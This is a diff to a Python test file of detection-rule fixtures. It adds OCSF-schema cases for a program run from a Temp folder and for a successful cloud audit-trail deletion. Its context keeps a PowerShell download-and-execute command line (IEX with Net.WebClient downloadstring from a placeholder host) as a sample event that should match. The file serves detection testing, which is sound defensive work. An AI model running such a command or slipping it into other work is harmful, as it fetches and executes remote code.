@@ -163,6 +163,17 @@ def test_rule_declares_a_logsource(path):
 
 # (selection name, event that SHOULD match, event that should NOT match)
 RULE_FIXTURES = {
+    # Rules on the common schema (enterprise plan 2.3): OCSF fields only.
+    "schema_process_from_temp": (
+        "selection",
+        {"attrs": {"ocsf": {"class_uid": 1007, "process": {"file": {"path": "C:\\Users\\bob\\AppData\\Local\\Temp\\x.exe"}}}}},
+        {"attrs": {"ocsf": {"class_uid": 1007, "process": {"file": {"path": "C:\\Windows\\System32\\notepad.exe"}}}}},
+    ),
+    "schema_cloud_audit_logging_disabled": (
+        "selection",
+        {"attrs": {"ocsf": {"class_uid": 6003, "api": {"operation": "DeleteTrail"}, "status": "Success"}}},
+        {"attrs": {"ocsf": {"class_uid": 6003, "api": {"operation": "DeleteTrail"}, "status": "Failure"}}},
+    ),
     "suspicious_powershell": (
         "selection_cmdline",
         {"command_line": "powershell -enc IEX(New-Object Net.WebClient).downloadstring('http://x')"},
